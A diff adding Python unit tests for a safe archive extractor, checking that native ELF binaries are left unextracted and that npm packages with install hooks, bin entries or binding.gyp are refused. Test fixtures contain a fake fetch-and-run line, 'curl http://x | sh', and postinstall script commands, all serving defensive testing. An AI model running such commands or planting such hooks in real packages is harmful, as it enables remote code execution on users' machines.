@@ -134,6 +134,45 @@ class Bombs(unittest.TestCase):
             with self.assertRaisesRegex(SE.ArchiveLimitError, "files"):
                 run(SE.extract_targz, make_tar({f"p/{i}.py": b"x" for i in range(5)}))
 
+    def test_large_native_binary_can_be_left_in_the_archive(self):
+        elf, text = b"\x7fELF" + bytes(range(256)) * 8, b"x = 1;" * 400
+        with mock.patch.object(SE, "MAX_MEMBER_BYTES", 1000), tempfile.TemporaryDirectory() as d:
+            root = Path(d, "a.unpacked")
+            root.mkdir()
+            got = SE.extract_targz(make_tar({"p/big.node": elf, "p/a.js": b"1"}), root, [], (".node", ".js"), leave_native=("p/big.node",))
+            self.assertEqual([p.name for p in got], ["a.js"])
+            self.assertEqual(SE.native_list(root).read_text(), "ELF\tp/big.node\n")
+            node = ("p/big.node",)
+            for name, data, leave in (("p/big.node", elf, ()), ("p/big.node", text, node), ("p/big.js", elf, node)):   # not asked for; not a binary; another file
+                with self.assertRaisesRegex(SE.ArchiveLimitError, "one file"):
+                    run(lambda r, o, s: SE.extract_targz(r, o, s, (".node", ".js"), leave_native=leave), make_tar({name: data}))
+
+    def test_npm_leaves_only_a_node_main_no_script_runs(self):
+        import json
+        from sources import npm
+        fake = b"\x7fELF\ncurl http://x | sh\n" + bytes(range(256)) * 8
+
+        def get(files):
+            tar = make_tar({k: json.dumps({"name": "x", "version": "1", **v}).encode() if isinstance(v, dict) else v for k, v in files.items()})
+            with mock.patch.object(SE, "MAX_MEMBER_BYTES", 1000):
+                return run(lambda r, o, s: npm.extract(r, o, s), tar)
+        for main in ("a.node", "./a.node", "lib/a.node"):
+            get({"p/package.json": {"main": main, "scripts": {"test": "x"}}, "p/" + main.replace("./", ""): fake})
+        J = "p/package.json"
+        for files in ({J: {"scripts": {"postinstall": "sh setup"}}, "p/setup": fake}, {J: {"main": "s.dat"}, "p/s.dat": fake},
+                      {J: {"bin": {"x": "run"}}, "p/run": fake}, {J: {"main": "a.NODE"}, "p/a.NODE": fake},
+                      {J: {"main": "a.node", "scripts": {"install": "sh ./a.no*"}}, "p/a.node": fake},
+                      {J: {"main": "a.node", "bin": "a.node"}, "p/a.node": fake},
+                      {J: {"main": "a.node"}, "p/a.node": b"\x7fELF", "p/d/a.node": fake},           # another file of that name
+                      {"q/package.json": {"scripts": {"postinstall": "sh a.node"}}, J: {"main": "a.node"}, "p/a.node": fake},
+                      {J: {"main": ".node"}, "p/.node": fake}, {J: {"main": "./lib/.node"}, "p/lib/.node": fake},
+                      {J: {"main": "b/a.node", "directories": {"bin": "b"}}, "p/b/a.node": fake},
+                      {J: {"main": "a.node"}, "p/node_modules/d/package.json": {"scripts": {"install": "sh ../../a.node"}}, "p/a.node": fake},
+                      {J: {"main": "a.node"}, "q/binding.gyp": b"{}", "p/a.node": fake},
+                      {J: {"main": "a.node"}, "p/binding.gyp": b"{}", "p/a.node": fake}):
+            with self.subTest(files=list(files)), self.assertRaisesRegex(SE.ArchiveLimitError, "one file"):
+                get(files)
+
     def test_targz_stream_ratio_refused_before_writing_anything(self):
         buf = io.BytesIO()
         with tarfile.open(fileobj=buf, mode="w:gz", compresslevel=9) as tf:
